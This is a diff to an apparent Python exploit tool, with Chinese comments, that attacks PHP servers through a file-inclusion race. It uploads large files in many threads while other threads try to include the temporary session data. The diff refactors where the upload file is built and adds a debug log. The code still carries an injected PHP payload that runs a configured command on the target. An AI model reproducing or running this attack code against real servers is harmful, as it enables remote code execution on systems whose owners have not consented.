@@ -55,7 +55,8 @@ def get_args() -> argparse.Namespace:
 
 
 def previsit(target: str) -> bool:
-    """预访问"""
+    """进行预先访问, 当发现目标大概率无法利用时, 返回 `False`"""
+    log.debug(f"{target} - 正在进行预访问")
     try:
         http.get(url=target).raise_for_status()
         return True
@@ -70,14 +71,10 @@ def previsit(target: str) -> bool:
 def upload(
     target: str,
     event: threading.Event,
+    file: UploadFile,
     keyword: str,
 ):
     """文件上传线程"""
-    file = UploadFile(
-        name="1.txt",
-        content=b"a" * 1024 * config.upload.size,
-        type=ContentType.plain,
-    )
     payload = f"<?php echo '{keyword}';{config.session.command} ?>"
 
     while event.is_set():
@@ -152,6 +149,11 @@ def attack(target: URL, no_previsit: bool):
 
     event = threading.Event()
     keyword = exp.rand.rand_word(12)
+    upload_file = UploadFile(
+        name="1.txt",
+        content=b"a" * 1024 * config.upload.size,
+        type=ContentType.plain,
+    )
 
     # 创建文件包含线程
     include_threads = exp.mt.create_threads(
@@ -170,6 +172,7 @@ def attack(target: URL, no_previsit: bool):
         kwargs={
             "target": target.root.url,
             "event": event,
+            "file": upload_file,
             "keyword": keyword,
         },
         n=config.upload.threads,
